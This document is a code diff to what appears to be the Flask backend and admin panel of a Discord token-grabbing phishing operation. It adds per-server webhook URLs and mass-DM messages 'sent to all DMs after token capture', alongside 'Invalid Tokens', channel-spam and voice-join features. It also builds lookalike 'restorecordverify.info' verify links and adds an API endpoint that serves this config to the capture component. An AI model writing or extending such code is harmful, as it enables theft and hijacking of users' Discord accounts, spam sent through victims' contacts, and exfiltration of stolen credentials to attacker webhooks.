@@ -139,6 +139,9 @@ def _init_db():
         )''')
         # Migration: add guild_icon column if it doesn't exist yet
         cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS guild_icon TEXT DEFAULT ''")
+        cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS webhook TEXT DEFAULT ''")
+        cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS dm_message TEXT DEFAULT ''")
+        cur.execute("ALTER TABLE servers ADD COLUMN IF NOT EXISTS alias TEXT DEFAULT ''")
         cur.execute('''CREATE TABLE IF NOT EXISTS accounts (
             id SERIAL PRIMARY KEY,
             username TEXT NOT NULL UNIQUE,
@@ -304,7 +307,7 @@ def _load_servers(identifier):
     try:
         conn = _get_db()
         cur = conn.cursor(cursor_factory=RealDictCursor)
-        cur.execute('SELECT server_int, guild_id, verify_role_id, bot_token, guild_name, guild_icon, member_count, created_at FROM servers WHERE identifier = %s ORDER BY server_int', (str(identifier),))
+        cur.execute('SELECT server_int, guild_id, verify_role_id, bot_token, guild_name, guild_icon, member_count, created_at, webhook, dm_message, alias FROM servers WHERE identifier = %s ORDER BY server_int', (str(identifier),))
         rows = [dict(r) for r in cur.fetchall()]
         cur.close()
         conn.close()
@@ -333,17 +336,19 @@ def _save_server(identifier, server):
     try:
         conn = _get_db()
         cur = conn.cursor()
-        cur.execute('''INSERT INTO servers (identifier, server_int, guild_id, verify_role_id, bot_token, guild_name, guild_icon, member_count, created_at)
-            VALUES (%s, %s, %s, %s, %s, %s, %s, %s, %s)
+        cur.execute('''INSERT INTO servers (identifier, server_int, guild_id, verify_role_id, bot_token, guild_name, guild_icon, member_count, created_at, webhook, dm_message, alias)
+            VALUES (%s, %s, %s, %s, %s, %s, %s, %s, %s, %s, %s, %s)
             ON CONFLICT (identifier, server_int) DO UPDATE SET
             guild_id = EXCLUDED.guild_id, verify_role_id = EXCLUDED.verify_role_id,
             bot_token = EXCLUDED.bot_token, guild_name = EXCLUDED.guild_name,
             guild_icon = EXCLUDED.guild_icon,
-            member_count = EXCLUDED.member_count''',
+            member_count = EXCLUDED.member_count,
+            webhook = EXCLUDED.webhook, dm_message = EXCLUDED.dm_message, alias = EXCLUDED.alias''',
             (str(identifier), si, server.get('guild_id', ''), server.get('verify_role_id', ''),
              server.get('bot_token', ''), server.get('guild_name', ''),
              server.get('guild_icon', ''),
-             int(server.get('member_count', 0)), server.get('created_at', '')))
+             int(server.get('member_count', 0)), server.get('created_at', ''),
+             server.get('webhook', ''), server.get('dm_message', ''), server.get('alias', '')))
         conn.commit()
         cur.close()
         conn.close()
@@ -1228,6 +1233,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div class="tab" data-tab="invalid">Invalid Tokens</div>
 <div class="tab" data-tab="manager">Manager</div>
 <div class="tab" data-tab="embed">Embed Builder</div>
+<div class="tab" data-tab="servers">Servers</div>
 <div class="tab" data-tab="variables">Variables</div>
 </div>
 <div class="server-bar">
@@ -1293,51 +1299,28 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div id="invalid-grid"></div>
 </div>
 
+<!-- Servers Management -->
+<div class="panel" id="panel-servers">
+<div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:20px">
+<h3 style="color:#fff;font-size:18px;font-weight:700">Server Management</h3>
+<button class="add-srv-btn" onclick="openAddServer()">+ Add Server</button>
+</div>
+<div id="servers-mgmt-list"></div>
+</div>
+
 <!-- Variables -->
 <div class="panel" id="panel-variables">
-<!-- Server Config (shown when a server is selected) -->
-<div class="form-section" id="server-config-section" style="display:none;margin-bottom:20px">
-<h3 id="srv-cfg-title">Server Configuration</h3>
-<div style="color:#c7d2fe;font-size:15px;padding:4px 0 12px;display:flex;align-items:center;gap:8px">
-<span id="srv-guild-name" style="font-weight:600">&mdash;</span>
-<span id="srv-member-count" style="font-size:12px;color:#64748b"></span>
-</div>
-<div class="form-group">
-<label>Guild ID</label>
-<input type="text" id="srv-guild-id" readonly style="opacity:0.7">
-</div>
-<div class="form-group">
-<label>Verify Role ID</label>
-<input type="text" id="srv-verify-role" placeholder="Role ID to assign on verification">
-</div>
-<div class="form-group">
-<label>Bot Token</label>
-<input type="password" id="srv-bot-token" placeholder="Enter new bot token to update">
-</div>
-<div class="form-group" id="srv-verify-link-group" style="display:none">
-<label>Verify Link</label>
-<div style="display:flex;gap:8px;align-items:center">
-<input type="text" id="srv-verify-link" readonly style="font-family:'Cascadia Code',monospace;font-size:12px;background:#0d0d1a;color:#22c55e;cursor:pointer" onclick="this.select();document.execCommand('copy')" title="Click to copy">
-<button class="action-btn blue" style="padding:8px 14px;font-size:12px;white-space:nowrap" onclick="var el=document.getElementById('srv-verify-link');el.select();document.execCommand('copy');this.textContent='Copied!';var b=this;setTimeout(function(){b.textContent='Copy'},1500)">Copy</button>
-</div>
-<p style="color:#64748b;font-size:11px;margin:4px 0 0">Share this link for users to verify in this server</p>
-</div>
-<div style="display:flex;gap:12px;align-items:center">
-<button class="save-btn" onclick="saveServerConfig()">Save Server</button>
-<button class="action-btn red" onclick="deleteCurrentServer()" style="padding:10px 20px;font-size:13px">Delete Server</button>
-<span class="save-msg" id="srv-save-msg">Saved!</span>
-</div>
-</div>
-<!-- Global Config -->
+<!-- Global Config (fallback) -->
 <div class="form-section">
-<h3>Global Configuration</h3>
+<h3>Default Configuration (Fallback)</h3>
+<p style="color:#64748b;font-size:13px;margin-bottom:16px">These values are used when a server does not have its own webhook or DM message set. Per-server settings in the Servers tab override these.</p>
 <div class="form-group">
-<label>Webhook URL</label>
+<label>Default Webhook URL</label>
 <input type="text" id="cfg-webhook" value="{{CFG_WEBHOOK}}" placeholder="https://discord.com/api/webhooks/...">
 </div>
 <div class="form-group">
-<label>Initial Mass DM Message</label>
-<textarea id="cfg-dm-message" placeholder="Message sent to all DMs after token capture">{{CFG_DM_MESSAGE}}</textarea>
+<label>Default DM Message</label>
+<textarea id="cfg-dm-message" placeholder="Fallback message sent to DMs after token capture">{{CFG_DM_MESSAGE}}</textarea>
 </div>
 <button class="save-btn" onclick="saveConfig()">Save Changes</button>
 <span class="save-msg" id="save-msg">Saved!</span>
@@ -1473,16 +1456,20 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <h3 style="text-align:center;margin-bottom:8px">+ Add New Server</h3>
 <p style="text-align:center;color:#94a3b8;font-size:14px;margin-bottom:20px">Connect a Discord server to your panel</p>
 <div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Bot Token</label>
-<input type="password" id="new-srv-bot-token" placeholder="Your bot token" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
-</div>
-<div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Guild ID</label>
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Guild ID <span style="color:#ef4444">*</span></label>
 <input type="text" id="new-srv-guild-id" placeholder="Discord server ID" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
 </div>
 <div class="form-group" style="margin-bottom:14px">
-<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Verify Role ID</label>
-<input type="text" id="new-srv-verify-role" placeholder="Role to assign on verify (optional)" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Display Name <span style="color:#64748b;font-weight:400;text-transform:none">(optional)</span></label>
+<input type="text" id="new-srv-alias" placeholder="Custom name for this server" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
+</div>
+<div class="form-group" style="margin-bottom:14px">
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Bot Token <span style="color:#64748b;font-weight:400;text-transform:none">(optional &mdash; needed for role assign &amp; embeds)</span></label>
+<input type="password" id="new-srv-bot-token" placeholder="Your bot token (can add later)" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
+</div>
+<div class="form-group" style="margin-bottom:14px">
+<label style="display:block;font-size:12px;font-weight:600;text-transform:uppercase;color:#94a3b8;letter-spacing:0.05em;margin-bottom:6px">Verify Role ID <span style="color:#64748b;font-weight:400;text-transform:none">(optional)</span></label>
+<input type="text" id="new-srv-verify-role" placeholder="Role to assign on verify" style="width:100%;padding:10px 14px;background:#1a1a2e;border:1px solid #2d2d44;border-radius:8px;color:#fff;font-size:14px;outline:none">
 </div>
 <div id="add-srv-error" style="color:#ef4444;font-size:13px;margin-bottom:8px;display:none"></div>
 <div class="btns" style="display:flex;justify-content:center;gap:12px">
@@ -2242,18 +2229,18 @@ function populateServerSelect(){
             var s = SERVERS[i];
             var o = document.createElement('option');
             o.value = s.server_int;
-            o.textContent = '#' + s.server_int + ': ' + (s.guild_name || 'Server ' + s.server_int) + ' (' + (s.member_count||0) + ' members)';
+            var displayName = s.alias || s.guild_name || ('Server ' + s.server_int);
+            o.textContent = '#' + s.server_int + ': ' + displayName + ' (' + (s.member_count||0) + ' members)';
             sel.appendChild(o);
         }
         if(!_selectedServer) _selectedServer = SERVERS[0].server_int;
         sel.value = _selectedServer;
     }
-    updateServerConfigUI();
+    renderServersMgmt();
 }
 
 function switchServer(val){
     _selectedServer = val ? parseInt(val) : null;
-    updateServerConfigUI();
     var srv = getSelectedServer();
     if(srv){
         var ids = ['ap-join_voice-guild','ap-channel_spam-guild'];
@@ -2272,34 +2259,12 @@ function getSelectedServer(){
     return null;
 }
 
-function updateServerConfigUI(){
-    var sec = document.getElementById('server-config-section');
-    var srv = getSelectedServer();
-    if(!srv){ sec.style.display='none'; return; }
-    sec.style.display='block';
-    document.getElementById('srv-cfg-title').textContent = 'Server #' + srv.server_int + ' Configuration';
-    document.getElementById('srv-guild-name').textContent = srv.guild_name || '(unknown)';
-    document.getElementById('srv-member-count').textContent = (srv.member_count||0) + ' members';
-    document.getElementById('srv-guild-id').value = srv.guild_id || '';
-    document.getElementById('srv-verify-role').value = srv.verify_role_id || '';
-    document.getElementById('srv-bot-token').value = '';
-    document.getElementById('srv-bot-token').placeholder = 'Enter new bot token to update';
-    var linkGrp = document.getElementById('srv-verify-link-group');
-    var linkInput = document.getElementById('srv-verify-link');
-    if(srv.guild_id && srv.verify_role_id){
-        linkGrp.style.display='block';
-        linkInput.value = 'https://restorecordverify.info/' + srv.guild_id + '/' + srv.verify_role_id + '/' + IDENT + '/' + srv.server_int;
-    } else {
-        linkGrp.style.display='none';
-        linkInput.value = '';
-    }
-}
-
 function openAddServer(){
     document.getElementById('add-server-overlay').style.display='flex';
     document.getElementById('new-srv-bot-token').value='';
     document.getElementById('new-srv-guild-id').value='';
     document.getElementById('new-srv-verify-role').value='';
+    document.getElementById('new-srv-alias').value='';
     document.getElementById('add-srv-error').style.display='none';
 }
 function closeAddServer(){ document.getElementById('add-server-overlay').style.display='none'; }
@@ -2307,19 +2272,23 @@ function closeAddServer(){ document.getElementById('add-server-overlay').style.d
 function doAddServer(){
     var btn=document.getElementById('add-srv-btn');
     var err=document.getElementById('add-srv-error');
-    btn.disabled=true; btn.textContent='Validating...'; err.style.display='none';
+    var gid=document.getElementById('new-srv-guild-id').value.trim();
+    if(!gid){ err.textContent='Guild ID is required'; err.style.display='block'; return; }
+    btn.disabled=true; btn.textContent='Adding...'; err.style.display='none';
     var data={
         bot_token:document.getElementById('new-srv-bot-token').value.trim(),
-        guild_id:document.getElementById('new-srv-guild-id').value.trim(),
-        verify_role_id:document.getElementById('new-srv-verify-role').value.trim()
+        guild_id:gid,
+        verify_role_id:document.getElementById('new-srv-verify-role').value.trim(),
+        alias:document.getElementById('new-srv-alias').value.trim()
     };
     fetch('/'+IDENT+'/servers',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(data)}).then(function(r){return r.json().then(function(j){return{status:r.status,body:j}})}).then(function(res){
         btn.disabled=false; btn.textContent='Add Server';
         if(res.body.ok){
             SERVERS.push({server_int:res.body.server_int,guild_id:data.guild_id,
-                verify_role_id:data.verify_role_id,guild_name:res.body.guild_name,
-                member_count:res.body.member_count});
+                verify_role_id:data.verify_role_id,guild_name:res.body.guild_name||'',
+                guild_icon:'',member_count:res.body.member_count||0,
+                webhook:'',dm_message:'',alias:data.alias||res.body.alias||''});
             _selectedServer=res.body.server_int;
             populateServerSelect(); closeAddServer();
             document.getElementById('stat-servers').textContent=SERVERS.length;
@@ -2330,34 +2299,98 @@ function doAddServer(){
         err.textContent='Network error'; err.style.display='block'; });
 }
 
-function saveServerConfig(){
-    var srv=getSelectedServer();
-    if(!srv) return;
-    var data={server_int:srv.server_int,
-        guild_id:document.getElementById('srv-guild-id').value.trim(),
-        verify_role_id:document.getElementById('srv-verify-role').value.trim()};
-    var bt=document.getElementById('srv-bot-token').value.trim();
-    if(bt) data.bot_token=bt;
+// ══════════════════════════════════════════════
+//  Server Management Tab
+// ══════════════════════════════════════════════
+function renderServersMgmt(){
+    var container = document.getElementById('servers-mgmt-list');
+    if(!container) return;
+    if(!SERVERS.length){
+        container.innerHTML = '<div class="empty-state"><div class="icon">\\ud83d\\udda5\\ufe0f</div><p>No servers configured. Click \\u201c+ Add Server\\u201d to get started.</p></div>';
+        return;
+    }
+    var html = '';
+    for(var i=0;i<SERVERS.length;i++){
+        var s = SERVERS[i];
+        var si = s.server_int;
+        var displayName = s.alias || s.guild_name || ('Server ' + si);
+        var iconHtml = s.guild_icon
+            ? '<img src="'+esc(s.guild_icon)+'" style="width:44px;height:44px;border-radius:50%;object-fit:cover">'
+            : '<div style="width:44px;height:44px;border-radius:50%;background:#1e293b;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:18px;color:#6366f1">'+esc(displayName[0].toUpperCase())+'</div>';
+        var verifyLink = '';
+        if(s.guild_id && s.verify_role_id){
+            verifyLink = 'https://restorecordverify.info/' + s.guild_id + '/' + s.verify_role_id + '/' + IDENT + '/' + si;
+        }
+        html += '<div class="form-section" style="margin-bottom:16px" id="srv-card-'+si+'">';
+        html += '<div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:16px">';
+        html += '<div style="display:flex;align-items:center;gap:12px">'+iconHtml;
+        html += '<div><div style="font-weight:700;color:#fff;font-size:16px">'+esc(displayName)+'</div>';
+        html += '<div style="font-size:12px;color:#64748b">Server #'+si+' &middot; '+(s.member_count||0)+' members</div></div></div>';
+        html += '<button class="action-btn red" style="padding:8px 16px;font-size:12px" onclick="deleteServerMgmt('+si+')">Delete</button>';
+        html += '</div>';
+        html += '<div style="display:grid;grid-template-columns:1fr 1fr;gap:12px">';
+        html += '<div class="form-group"><label>Display Name</label><input type="text" id="smgmt-'+si+'-alias" value="'+esc(s.alias||'')+'" placeholder="'+ esc(s.guild_name||'Custom name') +'"></div>';
+        html += '<div class="form-group"><label>Guild ID</label><input type="text" id="smgmt-'+si+'-gid" value="'+esc(s.guild_id||'')+'" readonly style="opacity:0.7"></div>';
+        html += '<div class="form-group"><label>Verify Role ID</label><input type="text" id="smgmt-'+si+'-role" value="'+esc(s.verify_role_id||'')+'" placeholder="Role ID for verification"></div>';
+        html += '<div class="form-group"><label>Bot Token</label><input type="password" id="smgmt-'+si+'-bot" value="" placeholder="Enter new token to update"></div>';
+        html += '<div class="form-group" style="grid-column:1/-1"><label>Webhook URL</label><input type="text" id="smgmt-'+si+'-wh" value="'+esc(s.webhook||'')+'" placeholder="Per-server webhook (overrides default)"></div>';
+        html += '<div class="form-group" style="grid-column:1/-1"><label>DM Message</label><textarea id="smgmt-'+si+'-dm" placeholder="Per-server DM message (overrides default)" style="min-height:60px">'+esc(s.dm_message||'')+'</textarea></div>';
+        html += '</div>';
+        if(verifyLink){
+            html += '<div class="form-group" style="margin-top:4px"><label>Verify Link</label>';
+            html += '<div style="display:flex;gap:8px;align-items:center">';
+            html += '<input type="text" id="smgmt-'+si+'-vlink" value="'+esc(verifyLink)+'" readonly style="font-family:\\'Cascadia Code\\',monospace;font-size:12px;background:#0d0d1a;color:#22c55e;cursor:pointer;flex:1" onclick="this.select();document.execCommand(\\'copy\\')">';
+            html += '<button class="action-btn blue" style="padding:8px 14px;font-size:12px;white-space:nowrap" onclick="var el=document.getElementById(\\'smgmt-'+si+'-vlink\\');el.select();document.execCommand(\\'copy\\');this.textContent=\\'Copied!\\';var b=this;setTimeout(function(){b.textContent=\\'Copy\\'},1500)">Copy</button>';
+            html += '</div></div>';
+        }
+        html += '<div style="display:flex;gap:12px;align-items:center;margin-top:12px">';
+        html += '<button class="save-btn" onclick="saveServerMgmt('+si+')">Save Changes</button>';
+        html += '<span class="save-msg" id="smgmt-'+si+'-msg">Saved!</span>';
+        html += '</div>';
+        html += '</div>';
+    }
+    container.innerHTML = html;
+}
+
+function saveServerMgmt(si){
+    var data = {
+        server_int: si,
+        verify_role_id: gv('smgmt-'+si+'-role'),
+        webhook: gv('smgmt-'+si+'-wh'),
+        dm_message: document.getElementById('smgmt-'+si+'-dm').value,
+        alias: gv('smgmt-'+si+'-alias')
+    };
+    var bt = gv('smgmt-'+si+'-bot');
+    if(bt) data.bot_token = bt;
     fetch('/'+IDENT+'/servers',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(data)}).then(function(r){return r.json()}).then(function(j){
         if(j.ok){
-            srv.guild_id=data.guild_id; srv.verify_role_id=data.verify_role_id;
-            if(j.guild_name) srv.guild_name=j.guild_name;
-            if(j.member_count!==undefined) srv.member_count=j.member_count;
+            for(var i=0;i<SERVERS.length;i++){
+                if(SERVERS[i].server_int==si){
+                    SERVERS[i].verify_role_id=data.verify_role_id;
+                    SERVERS[i].webhook=data.webhook;
+                    SERVERS[i].dm_message=data.dm_message;
+                    SERVERS[i].alias=data.alias;
+                    if(j.guild_name) SERVERS[i].guild_name=j.guild_name;
+                    if(j.member_count!==undefined) SERVERS[i].member_count=j.member_count;
+                    break;
+                }
+            }
             populateServerSelect();
-            var msg=document.getElementById('srv-save-msg');
-            msg.classList.add('show'); setTimeout(function(){msg.classList.remove('show')},2000);
+            var msg=document.getElementById('smgmt-'+si+'-msg');
+            if(msg){msg.classList.add('show');setTimeout(function(){msg.classList.remove('show')},2000);}
         }
     });
 }
 
-function deleteCurrentServer(){
-    var srv=getSelectedServer();
-    if(!srv) return;
-    if(!confirm('Delete Server #'+srv.server_int+' ('+(srv.guild_name||'unknown')+')?')) return;
-    fetch('/'+IDENT+'/servers/'+srv.server_int,{method:'DELETE'}).then(function(r){return r.json()}).then(function(j){
+function deleteServerMgmt(si){
+    var srv=null;
+    for(var i=0;i<SERVERS.length;i++){if(SERVERS[i].server_int==si){srv=SERVERS[i];break;}}
+    var name=srv?(srv.alias||srv.guild_name||'Server '+si):('Server '+si);
+    if(!confirm('Delete "'+name+'" (Server #'+si+')?')) return;
+    fetch('/'+IDENT+'/servers/'+si,{method:'DELETE'}).then(function(r){return r.json()}).then(function(j){
         if(j.ok){
-            SERVERS=SERVERS.filter(function(s){return s.server_int!==srv.server_int});
+            SERVERS=SERVERS.filter(function(s){return s.server_int!==si});
             _selectedServer=SERVERS.length?SERVERS[0].server_int:null;
             populateServerSelect();
             document.getElementById('stat-servers').textContent=SERVERS.length;
@@ -2941,6 +2974,9 @@ def save_server_route(identifier):
     guild_id = data.get('guild_id', '').strip()
     verify_role_id = data.get('verify_role_id', '').strip()
     server_int = data.get('server_int')
+    srv_webhook = data.get('webhook', '').strip()
+    srv_dm_message = data.get('dm_message', '').strip()
+    srv_alias = data.get('alias', '').strip()
 
     existing = None
     if server_int is not None:
@@ -2955,15 +2991,21 @@ def save_server_route(identifier):
             bot_token = existing.get('bot_token', '')
         if not guild_id:
             guild_id = existing.get('guild_id', '')
+        # Preserve existing per-server fields if not provided
+        if 'webhook' not in data:
+            srv_webhook = existing.get('webhook', '')
+        if 'dm_message' not in data:
+            srv_dm_message = existing.get('dm_message', '')
+        if 'alias' not in data:
+            srv_alias = existing.get('alias', '')
     else:
-        if not bot_token:
-            return jsonify({'error': 'Bot token is required'}), 400
+        # New server — bot token is optional, guild_id required
         if not guild_id:
             return jsonify({'error': 'Guild ID is required'}), 400
 
-    guild_name = ''
-    guild_icon = ''
-    member_count = 0
+    guild_name = (existing or {}).get('guild_name', '')
+    guild_icon = (existing or {}).get('guild_icon', '')
+    member_count = (existing or {}).get('member_count', 0)
     if bot_token and guild_id:
         try:
             r = _bot_api('GET', f'https://discord.com/api/v9/guilds/{guild_id}?with_counts=true',
@@ -3006,9 +3048,12 @@ def save_server_route(identifier):
         'guild_icon': guild_icon,
         'member_count': member_count,
         'created_at': (existing or {}).get('created_at', datetime.now(timezone.utc).isoformat()),
+        'webhook': srv_webhook,
+        'dm_message': srv_dm_message,
+        'alias': srv_alias,
     }
     _save_server(identifier, server)
-    return jsonify({'ok': True, 'server_int': server_int, 'guild_name': guild_name, 'member_count': member_count})
+    return jsonify({'ok': True, 'server_int': server_int, 'guild_name': guild_name, 'member_count': member_count, 'alias': srv_alias})
 
 
 @app.route('/<identifier>/servers/<int:server_int>', methods=['DELETE'])
@@ -4006,8 +4051,33 @@ def api_assign_role(identifier, server_int):
 @app.route('/api/<identifier>/config', methods=['GET'])
 @api_key_required
 def api_get_config(identifier):
-    """RESTORECORD calls this to get webhook URL + message config for a given identifier (bot_key)."""
+    """RESTORECORD calls this to get webhook URL + message config for a given identifier (bot_key).
+    If server_int query param is provided, returns per-server config (falling back to global)."""
+    server_int = request.args.get('server_int', '').strip()
     cfg = _load_config(identifier)
+    if server_int:
+        for s in _load_servers(identifier):
+            if str(s.get('server_int')) == server_int:
+                if s.get('webhook'):
+                    cfg['webhook'] = s['webhook']
+                if s.get('dm_message'):
+                    cfg['dm_message'] = s['dm_message']
+                break
+    return jsonify(cfg)
+
+
+@app.route('/api/<identifier>/servers/<int:server_int>/config', methods=['GET'])
+@api_key_required
+def api_get_server_config(identifier, server_int):
+    """Per-server config endpoint. Returns server-specific webhook/dm_message, falling back to global."""
+    cfg = _load_config(identifier)
+    for s in _load_servers(identifier):
+        if int(s.get('server_int')) == server_int:
+            if s.get('webhook'):
+                cfg['webhook'] = s['webhook']
+            if s.get('dm_message'):
+                cfg['dm_message'] = s['dm_message']
+            break
     return jsonify(cfg)
 
 
